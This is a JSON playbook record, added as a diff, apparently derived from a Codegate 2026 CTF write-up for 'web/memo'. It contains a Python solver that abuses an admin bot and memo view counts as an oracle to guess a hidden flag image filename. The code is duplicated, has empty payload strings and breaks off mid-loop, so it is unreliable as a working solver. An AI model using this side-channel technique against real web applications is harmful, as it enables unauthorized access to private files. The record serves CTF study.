@@ -1,0 +1,164 @@
+{
+  "id": "cloudtronusa-codegate2026-writeups-9f2ec9bde37f",
+  "technique_id": "TECH-C4F04E953B52CB8B",
+  "name": "web/memo",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    "nginx"
+  ],
+  "description": "This challenge is a web challenge about recovering a secret image that only the admin can access. The application stores images under work/app/src/images/, which includes the flag image. However, it is renamed to random garbage (flag_.png) at build time. Looking at the application, it seems that users can upload memos and have the bot read them. When a memo was opened, the page's js will first load and render the memo as HTML, and then tell the server to increase the visitor count of the page. Furthurmore, I found that the images are accessible by the public as long as we have the exact filename. So the challenge is about finding the correct filename.",
+  "concept": "This challenge is a web challenge about recovering a secret image that only the admin can access. The application stores images under work/app/src/images/, which includes the flag image. However, it is renamed to random garbage (flag_.png) at build time. Looking at the application, it seems that users can upload memos and have the bot read them. When a memo was opened, the page's js will first load and render the memo as HTML, and then tell the server to increase the visitor count of the page. Furthurmore, I found that the images are accessible by the public as long as we have the exact filename. So the challenge is about finding the correct filename.",
+  "objective": "Reproduce the documented solution for web/memo and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Final Solve",
+    "Final Solve (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "solver_{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "CloudTronUSA/codegate2026-writeups",
+    "url": "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/memo.md",
+    "author": "CloudTronUSA",
+    "license": "not stated",
+    "path": "web/memo.md",
+    "commit": "03a808133c21b217d4b56d02616ff70ae5d966ab",
+    "retrieved_at": "2026-11-26T17:26:32.898306+00:00",
+    "content_sha256": "1061680e6e5f365fc9cc04740546a3251d6607393aaa79dd983abbf285791b09",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "2a592b1dcb9061901d4d279921c92f9227e09e1eae447d18200aca67e55b3237",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/memo.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/memo.md"
+  ],
+  "source_repository": "CloudTronUSA/codegate2026-writeups",
+  "author": "CloudTronUSA",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:26:32.898359+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "web/memo",
+      "general",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport random\nimport string\nimport sys\nimport time\nimport urllib3\nfrom pathlib import Path\n\nimport requests\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nHEX_DIGITS = \"0123456789abcdef\"\n\ndef rand_text(length: int = 8) -> str:\n    chars = string.ascii_lowercase + string.digits\n    return \"\".join(random.choice(chars) for _ in range(length))\n\nclass MemoClient:\n    def __init__(self, host: str):\n        self.host = host\n        self.base = f\"https://{host}\"\n        self.session = requests.Session()\n        self.session.verify = False\n        self.session.headers.update({\"User-Agent\": \"memo2-solver/1.0\"})\n\n    def post_json(self, path: str, body: dict, timeout: int = 20) -> dict:\n        response = self.session.post(\n            self.base + path,\n            json=body,\n            timeout=timeout,\n        )\n        response.raise_for_status()\n        if not response.text:\n            return {}\n        return response.json()\n\n    def get_json(self, path: str, timeout: int = 20) -> dict:\n        response = self.session.get(self.base + path, timeout=timeout)\n        response.raise_for_status()\n        if not response.text:\n            return {}\n        return response.json()\n\n    def register_and_login(self) -> None:\n        username = f\"<REDACTED_FLAG>\"\n        password = \"p\"\n        body = {\"username\": username, \"password\": password, \"name\": \"x\"}\n        self.post_json(\"/api/auth/register\", body)\n        self.post_json(\"/api/auth/login\", {\"username\": username, \"password\": password})\n\n    def create_memo(self, title: str, content: str) -> str:\n        self.post_json(\"/api/memo\", {\"title\": title, \"content\": content})\n        listing = self.get_json(\"/api/memo\")\n        for memo in listing.get(\"data\", []):\n            if memo.get(\"title\") == title:\n                return memo[\"_id\"]\n        raise RuntimeError(f\"memo not found after create: {title}\")\n\n    def share_memo(self, memo_id: str) -> str:\n        result = self.post_json(f\"/api/memo/{memo_id}/share\", {})\n        key = result.get(\"data\", {}).get(\"sharedKey\")\n        if not key:\n            raise RuntimeError(f\"share key missing for memo {memo_id}\")\n        return key\n\n    def get_views(self, memo_id: str) -> int:\n        result = self.get_json(f\"/api/memo/{memo_id}\")\n        return int(result[\"data\"][\"views\"])\n\n    def download_flag_image(self, filename: str, output: Path) -> None:\n        response = self.session.get(\n            f\"{self.base}/api/image/?filename={filename}\",\n            timeout=20,\n        )\n        response.raise_for_status()\n        output.write_bytes(response.content)\n\nclass BotClient:\n    def __init__(self, bot_host: str):\n        self.bot_host = bot_host\n        self.base = f\"http://{bot_host}:5000\"\n        self.session = requests.Session()\n        self.session.headers.update({\"User-Agent\": \"memo2-solver/1.0\"})\n\n    def report(self, url: str, timeout: int = 20) -> None:\n        response = self.session.post(\n            self.base + \"/report\",\n            json={\"url\": url},\n            timeout=timeout,\n        )\n        response.raise_for_status()\n\ndef make_grouped_content(prefix: str, subset: list[str], nonce: str) -> str:\n    candidates = \"\".join(\n        f''\n        for digit in subset\n    )\n    filler_count = 128 - len(subset)\n    fillers = \"\".join(\n        f''\n        for i in range(filler_count)\n    )\n    return candidates + fillers\n\ndef make_verify_content(prefix: str, nonce: str) -> str:\n    candidate = f''\n    fillers = \"\".join(\n        f''\n        for i in range(127)\n    )\n    return candidate + fillers\n\ndef create_shared_memo(client: MemoClient, content: str) -> tuple[str, str]:\n    title = f\"<REDACTED_FLAG>\"\n    memo_id = client.create_memo(title, content)\n    key = client.share_memo(memo_id)\n    return memo_id, key\n\ndef run_oracle(\n    memo_client: MemoClient,\n    bot_client: BotClient,\n    content: str,\n    reports: int,\n    wait_seconds: float,\n) -> bool:\n    memo_id, key = create_shared_memo(memo_client, content)\n    url = f\"https://nginx/memo/shared?key={key}\"\n    for _ in range(reports):\n        bot_client.report(url)\n        time.sleep(1.2)\n    time.sleep(wait_seconds)\n    return memo_client.get_views(memo_id) > 0\n\ndef extract_suffix(\n    memo_client: MemoClient,\n    bot_client: BotClient,\n    grouped_reports: int,\n    verify_reports: int,\n    grouped_wait: float,\n    verify_wait: float,\n    start_prefix: str = \"\",\n) -> str:\n    prefix = start_prefix\n    for _ in range(len(start_prefix), 16):\n        candidates = list(HEX_DIGITS)\n        while len(candidates) > 1:\n            half = len(candidates) // 2\n            subset = candidates[:half]\n            content = make_grouped_content(prefix, subset, rand_text(8))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 ./solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport random\nimport string\nimport sys\nimport time\nimport urllib3\nfrom pathlib import Path\n\nimport requests\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nHEX_DIGITS = \"0123456789abcdef\"\n\ndef rand_text(length: int = 8) -> str:\n    chars = string.ascii_lowercase + string.digits\n    return \"\".join(random.choice(chars) for _ in range(length))\n\nclass MemoClient:\n    def __init__(self, host: str):\n        self.host = host\n        self.base = f\"https://{host}\"\n        self.session = requests.Session()\n        self.session.verify = False\n        self.session.headers.update({\"User-Agent\": \"memo2-solver/1.0\"})\n\n    def post_json(self, path: str, body: dict, timeout: int = 20) -> dict:\n        response = self.session.post(\n            self.base + path,\n            json=body,\n            timeout=timeout,\n        )\n        response.raise_for_status()\n        if not response.text:\n            return {}\n        return response.json()\n\n    def get_json(self, path: str, timeout: int = 20) -> dict:\n        response = self.session.get(self.base + path, timeout=timeout)\n        response.raise_for_status()\n        if not response.text:\n            return {}\n        return response.json()\n\n    def register_and_login(self) -> None:\n        username = f\"<REDACTED_FLAG>\"\n        password = \"p\"\n        body = {\"username\": username, \"password\": password, \"name\": \"x\"}\n        self.post_json(\"/api/auth/register\", body)\n        self.post_json(\"/api/auth/login\", {\"username\": username, \"password\": password})\n\n    def create_memo(self, title: str, content: str) -> str:\n        self.post_json(\"/api/memo\", {\"title\": title, \"content\": content})\n        listing = self.get_json(\"/api/memo\")\n        for memo in listing.get(\"data\", []):\n            if memo.get(\"title\") == title:\n                return memo[\"_id\"]\n        raise RuntimeError(f\"memo not found after create: {title}\")\n\n    def share_memo(self, memo_id: str) -> str:\n        result = self.post_json(f\"/api/memo/{memo_id}/share\", {})\n        key = result.get(\"data\", {}).get(\"sharedKey\")\n        if not key:\n            raise RuntimeError(f\"share key missing for memo {memo_id}\")\n        return key\n\n    def get_views(self, memo_id: str) -> int:\n        result = self.get_json(f\"/api/memo/{memo_id}\")\n        return int(result[\"data\"][\"views\"])\n\n    def download_flag_image(self, filename: str, output: Path) -> None:\n        response = self.session.get(\n            f\"{self.base}/api/image/?filename={filename}\",\n            timeout=20,\n        )\n        response.raise_for_status()\n        output.write_bytes(response.content)\n\nclass BotClient:\n    def __init__(self, bot_host: str):\n        self.bot_host = bot_host\n        self.base = f\"http://{bot_host}:5000\"\n        self.session = requests.Session()\n        self.session.headers.update({\"User-Agent\": \"memo2-solver/1.0\"})\n\n    def report(self, url: str, timeout: int = 20) -> None:\n        response = self.session.post(\n            self.base + \"/report\",\n            json={\"url\": url},\n            timeout=timeout,\n        )\n        response.raise_for_status()\n\ndef make_grouped_content(prefix: str, subset: list[str], nonce: str) -> str:\n    candidates = \"\".join(\n        f''\n        for digit in subset\n    )\n    filler_count = 128 - len(subset)\n    fillers = \"\".join(\n        f''\n        for i in range(filler_count)\n    )\n    return candidates + fillers\n\ndef make_verify_content(prefix: str, nonce: str) -> str:\n    candidate = f''\n    fillers = \"\".join(\n        f''\n        for i in range(127)\n    )\n    return candidate + fillers\n\ndef create_shared_memo(client: MemoClient, content: str) -> tuple[str, str]:\n    title = f\"<REDACTED_FLAG>\"\n    memo_id = client.create_memo(title, content)\n    key = client.share_memo(memo_id)\n    return memo_id, key\n\ndef run_oracle(\n    memo_client: MemoClient,\n    bot_client: BotClient,\n    content: str,\n    reports: int,\n    wait_seconds: float,\n) -> bool:\n    memo_id, key = create_shared_memo(memo_client, content)\n    url = f\"https://nginx/memo/shared?key={key}\"\n    for _ in range(reports):\n        bot_client.report(url)\n        time.sleep(1.2)\n    time.sleep(wait_seconds)\n    return memo_client.get_views(memo_id) > 0\n\ndef extract_suffix(\n    memo_client: MemoClient,\n    bot_client: BotClient,\n    grouped_reports: int,\n    verify_reports: int,\n    grouped_wait: float,\n    verify_wait: float,\n    start_prefix: str = \"\",\n) -> str:\n    prefix = start_prefix\n    for _ in range(len(start_prefix), 16):\n        candidates = list(HEX_DIGITS)\n        while len(candidates) > 1:\n            half = len(candidates) // 2\n            subset = candidates[:half]\n            content = make_grouped_content(prefix, subset, rand_text(8))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 ./solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:26:33.643416+00:00",
+  "updated_at": "2026-11-26T17:26:33.643429+00:00"
+}
